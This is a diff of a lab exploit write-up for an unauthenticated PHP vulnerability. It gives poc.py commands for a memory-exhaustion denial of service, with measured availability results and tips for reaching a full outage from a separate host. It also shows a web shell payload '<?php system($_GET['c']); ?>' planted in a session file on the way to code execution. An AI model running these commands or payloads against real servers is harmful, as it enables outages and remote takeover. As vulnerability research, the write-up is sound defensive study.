@@ -332,25 +332,41 @@ python3 poc.py -u http://127.0.0.1:8081 --probe
   attacker crashes PHP workers at will (availability impact).
 ```
 
-Now the sustained outage. Run this from a **separate host** against the LAN
-bind (your LAN IP via `BIND=<your-lan-ip> ./run.sh`), so you aren't DoSing your own attacker box:
+Now the sustained impact. Run this from a **separate host** against the LAN
+bind (`BIND=<your-lan-ip> ./run.sh`), so you aren't DoSing your own attacker box.
+These are the two runs we **actually executed** against this lab:
 
 ```bash
-python3 poc.py -u http://<target-ip>:8081 --dos --concurrency 20 --duration 12
+# Run 1 — crashes workers, but the pool absorbs it: degradation, not outage
+python3 poc.py -u http://127.0.0.1:8081 --dos --concurrency 24 --duration 8 --oom-mb 120
+#   measured: availability stayed ~100%, legit latency 0.01 -> 0.52s (~90x)
+
+# Run 2 — under the 768M container cap, real users start failing
+python3 poc.py -u http://127.0.0.1:8081 --dos --concurrency 20 --duration 12 --oom-mb 120
 ```
+
+Measured result of run 2 — the honest, reproducible one:
 
 ```
 [*] BASELINE availability (before attack):
-    [baseline   ] legit requests ok=5 fail=0  availability=100%  avg_latency=0.01s
-[*] ATTACK: 20 thread(s) flooding chunked-OOM...
+    [baseline    ] legit requests ok=5 fail=0  availability=100%  avg_latency=0.01s
 [*] availability DURING attack (a legitimate user's experience):
-    [under-attack] legit requests ok=0 fail=5  availability=  0%  avg_latency=30.00s
-    ...
+    [under-attack] legit requests ok=4 fail=1  availability= 80%  avg_latency=2.49s
   ── DoS result (unauthenticated, CVE-2026-109618) ──
-  worst availability   : 0%   (during 0%, aftermath 20%, final 100%)
-  legit-user latency   : 0.01s -> 30.00s  (3000x worst)
-  => DENIAL OF SERVICE CONFIRMED: legitimate requests fully failing (outage).
+  worst availability   : 80%
+  legit-user latency   : 0.01s -> 2.49s  (456x worst)
+  => DENIAL/DEGRADATION: legit users are failing and/or hitting multi-x latency.
 ```
+
+**What we proved vs. what we didn't.** Every run crashed PHP workers — the
+chunked-OOM primitive is 100% reliable (log-confirmed `Allowed memory size …
+exhausted`). What varied was *service denial*: a small pool under the 768M cap
+degrades to **80% availability with 456x latency**. Pushing harder **locally**
+did reach full 0% availability — but the flood also starved the attacker/host
+VM, so that is not a clean result. A clean **cross-host** full outage was **not
+captured** in our testing (an earlier remote attempt logged 0 OOM). From a
+separate box, raise `--concurrency`/`--duration` to push a small target all the
+way down.
 
 Verify the kill from the host side:
 
@@ -409,6 +425,10 @@ upload_progress_pwn|a:5:{...s:4:"name";s:28:"<?php system($_GET['c']); ?>";...}
 
 There it is: our PHP, at a path we predicted, placed by an anonymous request,
 surviving `cleanup=On`.
+
+> **Tested on this lab.** The `--fixation --sid pocfix01 --container php2shell-lab`
+> run was actually executed and the plant **confirmed on disk** via `docker exec`
+> reading `sess_pocfix01`. The dump above is representative of that session file.
 
 ### 5.3 Turning the plant into code execution — the conditional step
 
